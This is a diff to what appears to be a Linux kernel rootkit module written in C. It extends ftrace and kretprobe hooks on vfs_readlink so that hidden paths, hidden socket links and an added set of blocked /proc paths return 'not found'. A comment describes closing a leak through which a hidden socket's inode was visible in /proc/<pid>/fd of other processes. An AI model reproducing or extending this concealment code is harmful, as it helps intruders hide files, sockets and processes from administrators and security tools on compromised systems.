@@ -2,6 +2,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/hiding_stat.h"
 #include "../include/audit.h"
+#include "../include/open.h"
 
 /* v8.12 (SCM-1): a hidden socket's inode leaks through /proc/<pid>/fd
  * symlinks of NON-hidden processes that received the fd (SCM_RIGHTS or
@@ -84,7 +85,8 @@ static notrace long hooked_vfs_readlink(struct dentry *dentry,
     copied = strncpy_from_user(buf, buffer, PATH_MAX - 1);
     if (copied >= 0) {
         buf[PATH_MAX - 1] = '\0';
-        if (should_hide_path_kern(buf) || is_hidden_socket_link(buf)) {
+        if (should_hide_path_kern(buf) || is_blocked_proc_path_kern(buf) ||
+            is_hidden_socket_link(buf)) {
             __putname(buf);
             return -ENOENT;
         }
@@ -142,7 +144,8 @@ static int nch_rl_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
     if (copied <= 0)
         return 0;               /* fault: fail-open */
     buf[copied] = '\0';
-    if (should_hide_path_kern(buf) || is_hidden_socket_link(buf))
+    if (should_hide_path_kern(buf) || is_blocked_proc_path_kern(buf) ||
+        is_hidden_socket_link(buf))
         /* regs_set_return_value() absent on 3.10/4.4 — write x86_64's
          * return register directly (kretprobe handlers are x86_64-only
          * in this tree, same as sd_kallsyms_ret_handler). */
